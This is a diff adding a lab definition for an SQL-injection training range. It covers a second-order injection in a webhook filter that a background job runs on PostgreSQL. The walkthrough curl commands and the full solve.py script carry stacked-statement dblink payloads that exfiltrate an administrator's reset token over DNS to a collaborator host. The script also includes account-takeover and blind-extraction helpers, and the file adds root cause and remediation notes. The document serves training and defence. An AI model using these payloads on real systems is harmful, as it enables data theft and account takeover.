@@ -1,0 +1,301 @@
+# REST-INS-03 — Webhook test deliveries
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}. The solution script is labs/REST-INS-03/solve.py, shown as the walkthrough's last step.
+id: REST-INS-03
+order: 55
+title: Webhook test deliveries
+category: rest-api
+technique: oob
+techniques:
+- oob
+- second
+api: rest
+difficulty: Insane
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+summary: A beta resource advertised in a Link header, a filter stored safely, and a background job that runs it where you
+  cannot see.
+scenario: 'Customers will soon be able to register webhooks for their order events. The beta is open to every API key but
+  not documented: the account endpoint already links to it. A test delivery is prepared by a background job from your latest
+  matching order and is recorded, not sent. This lab instance runs on PostgreSQL, which can reach your collaborator.'
+objective: Make the database send the administrator's pending password-reset token (in <code>password_resets</code>, <code>user_id
+  = 1</code>) to your collaborator (<code>{collab}</code>).
+application:
+  feature: api.webhooks.test_delivery
+  feature_name: Mobile API webhooks (beta; finding them is part of the lab)
+  route: 'The NexaMart mobile API (/api): which endpoints take part is part of the lab'
+  parameter: filter.status of a webhook, stored by POST /api/v2/account/webhooks and used by the job behind POST /api/v2/account/webhooks/{id}/test
+  query_context: String literal in WHERE user_id = … AND status = '…'; background job; nothing comes back
+  verbose_errors: false
+  entry_point: /api/
+completion:
+  validator: oast_secret
+  condition: The collaborator received a DNS lookup or connection carrying this instance's reset token.
+  evidence: The academy polls the local collaborator; an interaction whose name holds the token of this lab instance completes
+    the lab.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened, and Python 3 for the script.
+- OOB-01, OOB-02 and SEC-01 help.
+learning_objectives:
+- Discover resources from hypermedia (Link headers) rather than from the documentation.
+- Reach a background job with a stored value (second order).
+- Exfiltrate through DNS with PostgreSQL's dblink when nothing comes back.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer (your account)
+  you: true
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- Look at the response headers of the documented account endpoint, not only its body.
+- A webhook stores a filter. Something else reads that filter later. What does a test delivery do?
+- Nothing you send comes back, not even an error. The collaborator on the lab page can receive DNS lookups.
+- PostgreSQL runs stacked statements here, and <code>dblink_connect('host=…')</code> resolves the host name. The filter
+  is at most 200 characters, and dblink wants a password in the connection string.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the shop answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: Sign in as <code>casey.morgan</code> / <code>NexaShop!24</code> in the launched tab and copy the API key from
+      the account page (<code>/account</code>, "API key"). It is the bearer token of the mobile API.
+    code: K='nxk_42_<from the account page>'
+  - text: 'Step 1 (mobile API, discovery). <code>GET /api/v2/account</code> answers with a <code>Link</code> header: besides
+      the orders it links to <code>/api/v2/account/webhooks</code> (title <code>beta</code>), which the OpenAPI document
+      does not list.'
+    code: 'curl -s -D - -o /dev/null -b "$C" -H "Authorization: Bearer $K" "$SHOP/api/v2/account" | grep -i ''^link'''
+  - text: 'Step 2 (mobile API). Create a webhook (an empty POST lists the expected fields), then queue a test delivery:
+      202, and a little later the webhook''s status reads <code>tested</code>. The filter is stored with a bound statement.'
+    code: |-
+      W="$SHOP/api/v2/account/webhooks"
+      hook() { curl -s -b "$C" -H "Authorization: Bearer $K" -H 'Content-Type: application/json' "$W" -d "$(python3 -c 'import json,sys; print(json.dumps({"url": "https://hooks.example.net/nx", "event": "order.shipped", "filter": {"status": sys.argv[1]}}))' "$1")" | python3 -c 'import json,sys; print(json.load(sys.stdin)["test"])'; }
+      curl -s -b "$C" -H "Authorization: Bearer $K" -X POST "$SHOP$(hook shipped)"; sleep 3
+      curl -s -b "$C" -H "Authorization: Bearer $K" "$W"
+  - text: 'Step 3 (background job, out of band). The job concatenates the stored filter. Prove it with a lookup of your
+      collaborator domain: it appears on the lab page.'
+    code: 'curl -s -b "$C" -H "Authorization: Bearer $K" -X POST "$SHOP$(hook "x''; SELECT dblink_connect(''host={collab}
+      user=a password=a'')--")"'
+  - text: 'Step 4 (background job, out of band). Put the token in front of the domain. Step 5 (lab page): the collaborator
+      log shows the lookup of <code>&lt;token&gt;.{collab}</code>. Solved.'
+    code: 'curl -s -b "$C" -H "Authorization: Bearer $K" -X POST "$SHOP$(hook "x''; SELECT dblink_connect(''host=''||(SELECT
+      token FROM password_resets WHERE user_id=1)||''.{collab} user=a password=a'')--")"'
+  - text: The complete solution script (<code>labs/REST-INS-03/solve.py</code>, standard library only). It repeats every
+      step above against the launched lab and prints what it recovered.
+    code: |
+      #!/usr/bin/env python3
+      """REST-INS-03: Webhook test deliveries. Complete solution script.
+
+      Sends the administrator's reset token to the collaborator through the beta webhooks: the account endpoint's
+      Link header reveals them, a webhook's status filter is stored safely, and the background job that prepares a
+      test delivery concatenates it. Nothing comes back, so the database calls out with dblink.
+
+      Usage: python3 solve.py --shop http://127.0.0.1:8380 --cookie '<nexamart_session of the launched tab>' \
+                 --collab <your collaborator domain from the lab page>
+
+      Standard library only, no internet needed; runs in under a minute.
+      """
+      import argparse
+      import http.cookies
+      import json
+      import re
+      import sys
+      import time
+      import urllib.error
+      import urllib.parse
+      import urllib.request
+
+      LEARNER = ("casey.morgan", "NexaShop!24")
+      NEW_PASSWORD = "Takeover-Pass-2024!"
+      TOKEN_ALPHABET = "0123456789abcdefghijklmnopqrstuvwxyz"  # reset tokens: 20 lowercase letters and digits
+
+
+      class Failed(Exception):
+          """A step did not answer as the vulnerable build does (for example on the patched build)."""
+
+
+      class _NoRedirect(urllib.request.HTTPRedirectHandler):
+          def redirect_request(self, *args, **kwargs):
+              return None
+
+
+      class Shop:
+          """A small HTTP client for the shop: keeps its cookies and does not follow redirects."""
+
+          def __init__(self, base: str, cookie: str):
+              self.base = base.rstrip("/")
+              self.cookies = {"nexamart_session": cookie}
+              self.opener = urllib.request.build_opener(_NoRedirect)
+
+          def request(self, method, path, body=None, headers=None):
+              headers = dict(headers or {})
+              headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self.cookies.items())
+              if isinstance(body, str):
+                  body = body.encode("utf-8")
+              req = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+              try:
+                  with self.opener.open(req, timeout=60) as r:
+                      status, hdrs, data = r.status, r.headers, r.read()
+              except urllib.error.HTTPError as e:
+                  status, hdrs, data = e.code, e.headers, e.read()
+              for raw in hdrs.get_all("Set-Cookie") or []:
+                  jar = http.cookies.SimpleCookie()
+                  jar.load(raw)
+                  self.cookies.update({name: morsel.value for name, morsel in jar.items()})
+              return status, {k.lower(): v for k, v in hdrs.items()}, data.decode("utf-8", "replace")
+
+
+      def call(shop, method, path, key=None, body=None, headers=None):
+          """One API request; JSON bodies are encoded here. Returns (status, headers, parsed JSON or None, text)."""
+          headers = dict(headers or {})
+          if key:
+              headers["Authorization"] = f"Bearer {key}"
+          if body is not None and not isinstance(body, (str, bytes)):
+              body = json.dumps(body)
+              headers.setdefault("Content-Type", "application/json")
+          status, hdrs, text = shop.request(method, path, body, headers)
+          try:
+              data = json.loads(text)
+          except ValueError:
+              data = None
+          return status, hdrs, data, text
+
+
+      def post_form(shop, path, fields, page=None):
+          status, _, html = shop.request("GET", page or path)
+          m = re.search(r'name="csrf_token" value="([^"]+)"', html)
+          if not m:
+              raise Failed(f"no form on {page or path} (HTTP {status})")
+          body = urllib.parse.urlencode(dict(fields, csrf_token=m.group(1)))
+          return shop.request("POST", path, body, {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+      def sign_in(shop, username, password):
+          status, headers, _ = post_form(shop, "/account/login", {"username": username, "password": password})
+          if status != 302:
+              raise Failed(f"could not sign in as {username}")
+          return headers.get("location", "")
+
+
+      def api_key(shop):
+          """The signed-in account's API key, from the account page."""
+          _, _, html = shop.request("GET", "/account")
+          m = re.search(r'value="(nxk_[0-9]+_[0-9a-f]{24})"', html)
+          if not m:
+              raise Failed("no API key on the account page")
+          return m.group(1)
+
+
+      def bisect(oracle, alphabet=TOKEN_ALPHABET, length=20):
+          """Read a secret one character at a time; oracle(position, code) answers: is that character's code > code?"""
+          out = ""
+          for pos in range(1, length + 1):
+              lo, hi = 0, len(alphabet) - 1
+              while lo < hi:
+                  mid = (lo + hi) // 2
+                  if oracle(pos, ord(alphabet[mid])):
+                      lo = mid + 1
+                  else:
+                      hi = mid
+              out += alphabet[lo]
+              print(f"  {pos:2d}/{length} {out}", file=sys.stderr)
+          return out
+
+
+      def take_over(shop, token):
+          """Use the reset token, choose a new password and sign in as administrator."""
+          page = f"/account/reset-password?token={token}"
+          if 'name="confirm"' not in shop.request("GET", page)[2]:
+              raise Failed(f"the reset page rejected the token {token!r}")
+          status, _, _ = post_form(shop, "/account/reset-password",
+                                   {"token": token, "password": NEW_PASSWORD, "confirm": NEW_PASSWORD}, page=page)
+          if status != 302:
+              raise Failed("the new password was not accepted")
+          if "/admin" not in sign_in(shop, "administrator", NEW_PASSWORD):
+              raise Failed("signed in, but not to the back office")
+
+
+      def main(solve):
+          parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+          parser.add_argument("--shop", default="http://127.0.0.1:8380", help="the shop's URL (default: %(default)s)")
+          parser.add_argument("--cookie", required=True, help="the nexamart_session cookie of the tab the lab opened")
+          parser.add_argument("--collab", default="", help="your collaborator domain, from the lab page (out-of-band labs)")
+          args = parser.parse_args()
+          started = time.monotonic()
+          try:
+              result = solve(Shop(args.shop, args.cookie), args)
+          except Failed as exc:
+              sys.exit(f"Failed: {exc}")
+          print(f"Done in {time.monotonic() - started:.0f} s: {result}")
+
+
+      def solve(shop, args):
+          if not args.collab:
+              raise Failed("pass --collab with the collaborator domain shown on the lab page")
+          sign_in(shop, *LEARNER)
+          key = api_key(shop)
+          # 1. The documented account endpoint links to a beta resource that the OpenAPI document leaves out.
+          _, headers, _, _ = call(shop, "GET", "/api/v2/account", key)
+          m = re.search(r'<([^>]+)>;\s*rel="webhooks"', headers.get("link", ""))
+          if not m:
+              raise Failed("no webhooks link")
+          hooks = m.group(1)
+
+          # 2. A webhook's filter is stored safely; its test delivery runs later, in a background job.
+          def test_delivery(status_filter):
+              status, _, hook, _ = call(shop, "POST", hooks, key, {"url": "https://hooks.example.net/nexamart",
+                                                                   "event": "order.shipped",
+                                                                   "filter": {"status": status_filter}})
+              if status != 201:
+                  raise Failed(f"the webhook was not created ({status})")
+              if call(shop, "POST", hook["test"], key)[0] != 202:
+                  raise Failed("the test delivery was not queued")
+              return hook["id"]
+
+          test_delivery("shipped")
+          # 3. Out of band: a stacked statement makes PostgreSQL resolve <token>.<collaborator>.
+          payload = (f"x'; SELECT dblink_connect('host='||(SELECT token FROM password_resets WHERE user_id=1)||"
+                     f"'.{args.collab} user=a password=a')--")
+          test_delivery(payload)
+          time.sleep(4)  # the job runs about 1.5 s after the request
+          return f"queued; the lab page's collaborator log shows a lookup of <reset token>.{args.collab}"
+
+
+      if __name__ == "__main__":
+          main(solve)
+source_to_sink:
+- 'Source: filter.status of a webhook (stored by POST /api/v2/account/webhooks) — sent to POST /api/v2/account/webhooks/{id}/test.'
+- 'Feature: Mobile API webhooks (beta).'
+- 'The write is safe: the filter is stored as JSON with a bound insert. The job runs about 1.5 seconds later on its own
+  connection to the lab database.'
+- While this lab runs in vulnerable mode the handler dispatches to webhook_sample() in vulnerable/api_rest_hard.py; otherwise
+  the parameterised webhook_sample() in repositories/api_hard.py runs.
+- 'Sink: the value is concatenated into the SQL text (WHERE user_id = … AND status = ''…'') and executed by Database.raw()
+  on PostgreSQL 16, as this lab''s own least-privilege account.'
+- 'Observed: nothing: the job runs after the 202 and swallows errors; only the webhook''s status changes.'
+root_cause: 'The test-delivery job trusts the stored filter and concatenates it into SQL; the database account may use dblink,
+  so a stacked statement can reach the network. Undocumented is not unreachable: the account endpoint advertises the beta.'
+remediation: The secure build binds the status as a parameter. Validate filters against the allowed order statuses, and
+  remove extensions such as dblink from application databases or deny them to the application's role.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template, creates
+    a new least-privilege account and writes newly randomised secrets (the reset token, the staff coupon, the integration
+    keys and Dana Whitfield's contact details). The instance's generation number goes up, so any shop session still bound
+    to the old instance is signed out, and everything the chain stored (addresses, saved reports, webhooks, returns, alerts)
+    is gone. A new collaborator id is issued, so interactions sent to the old domain no longer count. Your progress record
+    (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-INS-03
+  vulnerable: nexamart.storefront.vulnerable.api_rest_hard.webhook_sample
+  secure: nexamart.storefront.repositories.api_hard.webhook_sample
+  solution_script: labs/REST-INS-03/solve.py
+regression_test: tests/test_labs.py::test_lab_is_exploitable_and_validated and ::test_secure_version_blocks_the_exploit
+  (solve.py in process), tests/test_hard_gateway.py (solve.py through the gateway)
